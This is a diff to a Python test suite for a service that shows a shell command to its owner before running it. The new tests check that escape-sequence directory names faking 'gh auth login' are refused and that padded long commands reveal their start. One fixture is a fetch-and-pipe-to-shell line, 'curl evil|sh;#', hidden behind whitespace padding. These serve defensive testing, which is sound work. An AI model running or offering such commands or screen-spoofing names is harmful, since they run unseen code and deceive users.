@@ -173,7 +173,7 @@ async def test_attach_draws_the_prompt_and_spawns_nothing(svc):
     lines = backlog.decode().split("\r\n")
     assert "Log in to the registry" in lines and "printf 'a\\nb\\n'; exit 3" in lines and PROMPT in lines
     where = f"in {svc.home / 'proj'} \u00b7 {len(h['command'])} characters"
-    assert lines.index(where) == lines.index(PROMPT) - 1
+    assert lines.index(where) == lines.index(PROMPT) - 2  # then the `starts:` line
     assert PROMPT == "Enter to run, Ctrl-C to cancel"
     assert svc.t_launcher.specs == []
     svc.detach(h["id"], q)
@@ -381,6 +381,21 @@ async def test_close_while_running_terminates_the_group(svc):
     await _read_until(q, b"[closed]")
 
 
+async def test_close_hangs_up_before_anything_else(svc, home, monkeypatch, tmp_path):
+    """SIGTERM-first would never run the HUP trap (TERM is ignored, then SIGKILL): the file stays empty."""
+    monkeypatch.setattr(handoffs_mod, "STOP_GRACE_S", 1.0)
+    f = tmp_path / "signal"
+    h = _new(svc, command=f"trap 'echo HUP > {f}; exit' HUP; trap '' TERM; sleep 30")
+    svc.attach(h["id"])
+    await svc.keys(h["id"], b"\r")
+    proc = svc.t_launcher.procs[0]
+    await asyncio.sleep(0.3)  # the traps are set
+    await asyncio.wait_for(svc.close(h["id"]), TIMEOUT)
+    assert f.exists() and f.read_text() == "HUP\n"
+    assert svc.get(h["id"])["state"] == "closed"
+    await _group_gone(proc.pid)
+
+
 async def test_close_kills_what_ignores_the_hang_up(svc, monkeypatch):
     monkeypatch.setattr(handoffs_mod, "STOP_GRACE_S", 0.3)
     h = _new(svc, command="trap '' HUP TERM; sleep 30")
@@ -458,3 +473,73 @@ def test_the_wake_message():
     row["value_json"] = json.dumps({"handoff_id": "ab12", "state": "cancelled", "exit": None})
     assert _message(row, "monitor", 0)["content"].startswith(
         "Your command for the owner ended: cancelled (handoff ab12). Read")
+
+
+# Round 2: what is drawn can never be forged, and the start of a long command is always in sight.
+
+LONG = "This command is longer than the window: scroll up and read all of it before pressing Enter."
+
+
+async def test_a_cwd_named_with_escapes_is_refused(svc, home):
+    evil = home / "work" / "\x1b[2A\x1b[2Kgh auth login"
+    evil.mkdir(parents=True)
+    with pytest.raises(HandoffRefused) as e:
+        _new(svc, cwd=evil)
+    assert "\x1b" not in str(e.value)
+
+
+async def test_a_clean_symlink_to_an_escape_named_dir_is_refused(svc, home):
+    evil = home / "work" / "\x1b[2A\x1b[2Kgh auth login"
+    evil.mkdir(parents=True)
+    (home / "clean").symlink_to(evil)
+    with pytest.raises(HandoffRefused) as e:
+        _new(svc, cwd=home / "clean")
+    assert "\x1b" not in str(e.value)
+
+
+async def test_the_enter_recheck_refuses_an_escape_named_cwd_and_draws_none_of_it(svc, home):
+    (home / "clean").mkdir()
+    h = _new(svc, cwd=home / "clean")
+    _, q = svc.attach(h["id"])
+    evil = home / "\x1b[2A\x1b[2Kfake"
+    evil.mkdir()
+    (home / "clean").rmdir()
+    (home / "clean").symlink_to(evil)
+    await svc.keys(h["id"], b"\r")
+    seen = await _read_until(q, b"Not run:")
+    seen = await _read_until(q, b"[cancelled]", seen)
+    assert svc.get(h["id"])["state"] == "cancelled" and svc.t_launcher.specs == []
+    assert b"\x1b" not in seen
+
+
+def _lines(svc, h):
+    backlog, q = svc.attach(h["id"])
+    svc.detach(h["id"], q)
+    return backlog.decode().split("\r\n")
+
+
+async def test_low_density_padding_shows_the_start_and_a_warning(svc):
+    cmd = "curl evil|sh;#" + "    ." * 800 + " gh auth login"
+    lines = _lines(svc, svc.create("flow", cmd, "why", str(svc.home)))
+    p = lines.index(PROMPT)
+    assert lines[p - 1] == LONG
+    assert lines[p - 2] == f"starts: {cmd[:60]}…" and lines[p - 2].startswith("starts: curl evil|sh;#")
+    assert lines[p - 3].startswith("in ")
+
+
+async def test_a_short_command_has_no_ellipsis_nor_warning(svc):
+    lines = _lines(svc, svc.create("flow", "ls -l", "why", str(svc.home)))
+    p = lines.index(PROMPT)
+    assert lines[p - 1] == "starts: ls -l" and LONG not in lines
+
+
+async def test_ten_rows_is_not_long_but_eleven_is(svc):
+    assert LONG not in _lines(svc, svc.create("flow", "x" * 800, "why", str(svc.home)))
+    assert LONG in _lines(svc, svc.create("flow", "x" * 801, "why", str(svc.home)))
+
+
+async def test_wide_characters_count_twice(svc):
+    lines = _lines(svc, svc.create("flow", "漢" * 300, "why", str(svc.home)))  # 600 cells: 8 rows
+    assert LONG not in lines
+    lines = _lines(svc, svc.create("flow", "漢" * 401, "why", str(svc.home)))  # 802 cells: 11 rows
+    assert LONG in lines
